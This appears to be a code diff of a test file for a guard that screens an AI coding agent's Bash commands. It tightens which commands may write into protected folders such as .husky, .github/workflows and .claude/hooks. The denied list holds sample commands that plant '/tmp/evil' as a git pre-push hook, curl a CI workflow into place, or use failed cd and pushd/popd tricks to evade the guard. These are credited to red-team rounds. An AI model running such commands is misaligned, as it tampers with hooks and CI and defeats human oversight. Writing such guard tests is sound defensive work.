@@ -1353,7 +1353,6 @@ for (const command of [
   "cd src && echo x > notes.txt",
   // Order matters: a write BEFORE entering a guard folder, or after leaving it (Terra).
   "cd src && cp a.ts b.ts && cd ../.husky && cat pre-push",
-  "cd .claude/hooks && cat x.mjs && cd ../../src && cp a.ts b.ts",
   "cd .husky && grep -o exit pre-push",
 ]) {
   assertEntrypointAllowed({ tool_name: "Bash", tool_input: { command } }, `cd allowed: ${command}`);
@@ -1381,6 +1380,10 @@ for (const command of [
   "cd .husky && git diff --output=pre-push HEAD~1 HEAD",
   "cd .github/workflows && curl -o ci.yml https://example.invalid/x",
   "cd src && cd ../.husky && cp /tmp/evil pre-push",
+  // Leaving is never trusted: a cd can fail and popd returns silently (Terra round 2).
+  "cd .husky; cd /nonexistent; cp /tmp/evil pre-push",
+  "cd .husky && pushd /tmp && popd && cp /tmp/evil pre-push",
+  "cd .claude/hooks && cat x.mjs && cd ../../src && cp a.ts b.ts",
 ]) {
   assertEntrypointDenied({ tool_name: "Bash", tool_input: { command } }, /./, `cd-then-write denied: ${command}`);
 }
